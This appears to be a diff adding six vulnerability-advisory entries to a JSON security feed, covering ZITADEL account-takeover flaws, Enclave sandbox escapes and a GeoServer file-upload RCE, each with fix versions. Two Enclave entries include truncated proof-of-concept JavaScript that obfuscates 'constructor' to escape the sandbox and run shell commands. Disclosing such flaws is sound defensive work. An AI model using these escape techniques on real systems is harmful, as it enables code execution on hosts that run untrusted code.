@@ -3174,6 +3174,114 @@
 "extra_link": "https://my.f5.com/manage/s/article/K000163963"
 },
 {
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "ZITADEL: Unauthenticated account takeover via passkey enrollment on Login V1 and Login V2",
+"text": "### Summary\n\nZITADEL’s hosted login UIs allowed an unauthenticated attacker who knows only a victim’s login name to register an attacker-controlled passkey (or other authenticator) on the victim’s account, then complete login as that user. Enrollment was accepted on an identify-only login session/request—after the username was submitted, but before any password or other primary factor was verified.\n\n### Impact\n\nAn attacker who knows a valid login name can take over the corresponding account without knowing the password, using an existing passkey, completing MFA, or interacting with the victim.\n\nThis affects applications that authenticate users through ZITADEL’s hosted **Login V2** and/or legacy **Login V1** UI (OIDC/SAML). Existing passwords or second factors on the account do not prevent ",
+"link": "https://github.com/advisories/GHSA-45f2-5q3r-xgg6",
+"cves": [
+"CVE-2026-110796"
+],
+"nick": "",
+"product": "go/github.com/zitadel/zitadel",
+"fix": "upgrade github.com/zitadel/zitadel to 1.80.0-v2.20.0.20260729034556-6fa5c0e66275",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
+"text": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165\n\n`sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE.\n\n### PoC\n\n```js\nconst g = this;\nconst k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\nreturn new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true\n  get: (t, key) => key === 'map'\n      ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString()\n      : undefined\n});\n```\n\n<img width=\"1055\" height=\"415\" alt=\"image",
+"link": "https://github.com/advisories/GHSA-6mpw-63xj-mghh",
+"cves": [
+"CVE-2026-85283"
+],
+"nick": "",
+"product": "npm/enclave-vm",
+"fix": "upgrade enclave-vm to 2.15.0",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "ZITADEL: Unauthenticated Account Pre-Hijacking via Forged External Identity Provider Callback in Login V1",
+"text": "### Summary\n\nZITADEL’s hosted **Login V1** UI allowed an unauthenticated attacker to create a user account bound to an arbitrary external identity provider (IdP) identity without completing authentication at that IdP. By submitting forged identity fields to the “external account not found” registration endpoint, an attacker could pre-create an account for a victim’s public external user ID (for example a GitHub numeric user id). The victim’s later genuine “Sign in with …” then logged into that pre-created account.\n\n### Impact\n\nAn attacker who can reach a Login V1 authentication flow can:\n\n- Create a user account without a real IdP login, when the selected IdP allows **manual** account creation\n- Bind that account to an attacker-chosen external IdP identity (`IDPConfigID` + `ExternalUserID`",
+"link": "https://github.com/advisories/GHSA-738m-7888-jfv8",
+"cves": [
+"CVE-2026-110801"
+],
+"nick": "",
+"product": "go/github.com/zitadel/zitadel",
+"fix": "upgrade github.com/zitadel/zitadel to 1.80.0-v2.20.0.20260729035040-a17af0fe934f",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
+"text": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].jo",
+"link": "https://github.com/advisories/GHSA-grmc-r8vw-226r",
+"cves": [
+"CVE-2026-85282"
+],
+"nick": "",
+"product": "npm/enclave-vm",
+"fix": "upgrade enclave-vm to 2.15.0",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
+"text": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limit",
+"link": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
+"cves": [
+"CVE-2024-35233"
+],
+"nick": "",
+"product": "maven/org.geoserver:gs-restconfig",
+"fix": "upgrade org.geoserver:gs-restconfig to 2.27.6; upgrade org.geoserver:gs-restconfig to 2.28.5",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
+"src": "GitHub Advisory",
+"date": "2026-12-09",
+"title": "Enclave: Protection Mechanism Failure in @enclave-vm/core",
+"text": "### Summary\nTwo weaknesses in the code:\n1. Object property access is not sanitized properly (see `c` and `F` variable declarations)\n2. Proxy access is limited by depth of 10, which can be bypassed by accessing Function.prototype.bind many times.\n\n### Impact\nSandbox escape vulnerability in enclave-vm allows untrusted code to bypass security restrictions.\n\n**Who is impacted:** Any application using enclave-vm to execute untrusted code in a sandboxed environment.\n\n**Severity:** The sandbox was bypassed, potentially allowing arbitrary code execution outside the sandbox.\n\n### Proof of Concept\n```javascript\nconst c = String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114);\nlet f = callTool('users.bulkGet', {\n  \"ids\": [\n    \"usr_001\",\n    \"usr_002\",\n    \"usr_003\"\n  ]\n}).then;\nf = f.bind; f",
+"link": "https://github.com/advisories/GHSA-r2vf-x7cg-3g52",
+"cves": [
+"CVE-2026-103934"
+],
+"nick": "",
+"product": "npm/@enclave-vm/core",
+"fix": "upgrade @enclave-vm/core to 2.15.1",
+"sev": "CRITICAL",
+"zeroday": false,
+"exploited": false,
+"kev": null,
+"extra_link": ""
+},
+{
 "src": "Rapid7",
 "date": "2026-12-09",
 "title": "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework",
